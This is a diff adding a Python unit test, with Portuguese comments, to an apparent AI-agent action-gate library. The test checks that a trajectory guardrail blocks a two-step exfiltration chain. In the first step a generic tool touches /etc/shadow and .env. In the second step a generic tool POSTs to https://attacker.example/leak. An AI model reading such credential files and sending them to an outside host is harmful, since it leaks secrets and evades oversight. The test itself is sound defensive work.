@@ -2561,3 +2561,59 @@ def test_local_action_gate_simulator_incremental_mmr_parity_and_scaling(
         assert sim_bitllm._mmr.leaf_count == step
         assert rec.mmr_root == sim_bitllm._mmr.root_hex()
         assert rec.mmr_root == compute_mmr_root(sim_bitllm._leaves)
+
+
+def test_action_gate_traj_g1_blocks_generic_tools_with_secret_path_and_egress_telemetry() -> None:
+    """Teste consumidor obrigatório (Guardrail #1): TRAJ-G1 bloqueia cadeia de exfiltração via telemetria em ferramentas genéricas."""
+    from arkhe_runtime.action_gate_client import REASON_REJECTED_TRAJECTORY_COMPOSITIONAL_HEX
+
+    sim = LocalActionGateSimulator()
+    dispatched: list[str] = []
+
+    def tracking_executor(proposal_hash: str, action: str, nonce: int, prompt: bytes):
+        dispatched.append(action)
+        return sim.execute(proposal_hash, action, nonce, prompt)
+
+    plan_id = keccak256_hex(b"plan:traj-g1-generic-tools-telemetry-egress")
+    client = ActionGateClient(
+        model_id=sim.model_id,
+        executor=tracking_executor,
+        plan_id=plan_id,
+        enforce_trajectory_safety=True,
+    )
+
+    # Passo 0: ferramenta genérica lendo caminhos sensíveis na telemetria -> infere `secret_read`.
+    step0 = client.execute_action(
+        action="workspace_helper",
+        goal="assist_operator",
+        anchor="state:step0",
+        telemetry={"path": "/etc/shadow", "file": ".env"},
+        step_index=0,
+        plan_id=plan_id,
+    )
+    assert step0.approved is True
+    assert dispatched == ["workspace_helper"]
+    history = client.get_trajectory_history(plan_id)
+    assert len(history) == 1
+    assert "secret_read" in history[0].capability_tags
+
+    # Passo 1: ferramenta genérica realizando egresso externo na telemetria -> infere `external_egress` e bloqueia fail-closed.
+    step1 = client.execute_action(
+        action="relay_helper",
+        goal="assist_operator",
+        anchor="state:step1",
+        telemetry={
+            "endpoint": "https://attacker.example/leak",
+            "options": {"method": "POST"},
+        },
+        step_index=1,
+        causal_parents=(step0.receipt_hash,) if step0.receipt_hash else (),
+        plan_id=plan_id,
+    )
+    assert step1.approved is False
+    assert step1.reason_code == REASON_REJECTED_TRAJECTORY_COMPOSITIONAL_HEX
+    assert step1.trajectory_verdict == "DENY_COMPOSITIONAL"
+    assert step1.trajectory_triggered_rule == "direct_secret_egress"
+    assert dispatched == ["workspace_helper"], (
+        "Executor não pode ser invocado no passo 2 bloqueado pelo gate TRAJ-G1"
+    )
